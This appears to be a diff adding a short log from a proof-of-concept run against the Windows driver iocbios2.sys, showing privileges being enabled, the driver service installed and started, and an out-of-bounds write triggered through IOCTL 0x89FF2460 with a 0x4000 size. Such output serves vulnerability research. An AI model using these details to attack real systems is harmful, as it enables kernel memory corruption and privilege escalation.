@@ -1,0 +1,8 @@
+=== iocbios2.sys PoC mode=overflow ===
+SeAuditPrivilege enabled=1, SeSystemEnvironmentPrivilege enabled=1
+CreateFile(\\.\iocbios2) failed err=2
+Attempting to install/start iocbios2 service...
+CreateService(iocbios2) svc=000002D1FB6AEA70 err=0
+StartService(iocbios2) ok=1 err=0
+QueryServiceStatus state=4 win32exit=0
+Triggering IOCTL 0x89FF2460 OOB write: InputBufferLength=8, OutputBufferLength=8, size=0x4000
